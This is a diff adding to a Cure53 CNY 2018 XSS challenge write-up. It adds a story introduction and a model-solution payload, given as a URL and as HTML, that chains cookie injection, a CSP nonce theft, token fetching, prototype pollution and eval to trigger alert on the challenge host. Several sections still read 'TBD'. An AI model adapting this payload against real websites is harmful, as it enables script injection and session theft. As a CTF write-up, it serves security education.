@@ -2,7 +2,9 @@ Welcome to the Write-Up of the Cure53 CNY Challenge 2018. The challenge was brou
 
 ## The Challenge:
 
-This time, the challenge was themed after Chinese New Year involving several animals. TBD
+This time, the challenge was themed after Chinese New Year involving several animals. Amongst them, the dog, who was asked to save 2018 by stealing the golden egg from the greedy rooster.
+
+Needless to say, the golden egg was the token to get access to and alert and the challengers and contestants needed to help said dog to retrieve the egg and exfiltrate it. As usual with Cure53 XSS challenges, the test-bed was very secure and made use of the latest and greatest security technologies to protect the golden egg from being stolen.
 
 ## Model Solution:
 Below you can find the model solution we created to prove to ourselves that it was truly possible to solve the challenge.
@@ -11,6 +13,17 @@ Below you can find the model solution we created to prove to ourselves that it w
 ```
 https://henhouse.cure53.berlin/?key=.element.innerHTML&value=<svg+onload="cookie=%60user=document.body.innerHTML%253Dx.innerText%2Bdocument.scripts[0].nonce%2By.innerText\x2F\x2F;domain=cure53.berlin`;name=`fetch('\x2Ftoken.php').then(x=>x.text()).then(token2=>location=pathway.firstChild.textContent.trim()%2Btoken2%2B\\x60%26xss=<xmp+id=x><iframe+srcdoc=\x27<script+nonce=<\x2Fxmp><xmp+id=y>>alert(document.scripts[0].nonce)<\x2Fscript>\x27><\x2Fxmp><script+id=welcomeMsg><\x2Fscript><p+id=Wo%2526%2523119%3B+x=\x27\\x60)%60;url=new%20webkitURL(secure.href);token1=url.searchParams.get(%27token%27);url.pathname=%27\x2Findex.php\x2F.css%27;url.search=%27file[__proto__][]=\x2Fi%26file[headers][range]=bytes=1082-1091%26file[eval(name)]%26file[dataType]=script%26file[cache]=0%26token=%27%2Btoken1;location=url">
 ```
+
+**HTML:**
+```html
+<svg+onload="cookie=%60user=document.body.innerHTML%253Dx.innerText%2Bdocument.scripts[0].nonce%2By.innerText\x2F\x2F;domain=cure53.berlin`;
+name=`fetch('\x2Ftoken.php').then(x=>x.text()).then(token2=>location=pathway.firstChild.textContent.trim()%2Btoken2%2B\\x60%26xss=<xmp+id=x><iframe+srcdoc=\x27<script+nonce=<\x2Fxmp><xmp+id=y>>
+alert(document.scripts[0].nonce)<\x2Fscript>\x27><\x2Fxmp><script+id=welcomeMsg><\x2Fscript><p+id=Wo%2526%2523119%3B+x=\x27\\x60)%60;url=new%20webkitURL(secure.href);token1=url.searchParams.get(%27token%27);
+url.pathname=%27\x2Findex.php\x2F.css%27;url.search=%27file[__proto__][]=\x2Fi%26file[headers][range]=bytes=1082-1091%26file[eval(name)]%26file[dataType]=script%26file[cache]=0%26token=%27%2Btoken1;location=url">
+```
+As you can see, the trick to solve the challenge was to bypass three different security obstacles:
+
+TBD
 
 ## Winners:
 
@@ -21,7 +34,7 @@ Now, let us present to you the winners of the challenge. If _they_ are unable to
 
 ## Relevant/Winning Vectors:
 
-### The shortest submission by @BenHayak, 429 bytes
+### The shortest submission by @BenHayak, 429 bytes (426 after the challenge ended already)
 
 **URL:**
 ```
@@ -355,5 +368,7 @@ Wow, {{user}}!
 
 
 ## Final Words:
+
+Thanks everyone again for joining the challenge and spending time with our seemingly unsolvable tasks. We hope everyone enjoyed it and learned a bit or two. We have already done our homework and paid the winners.
 
 TBD
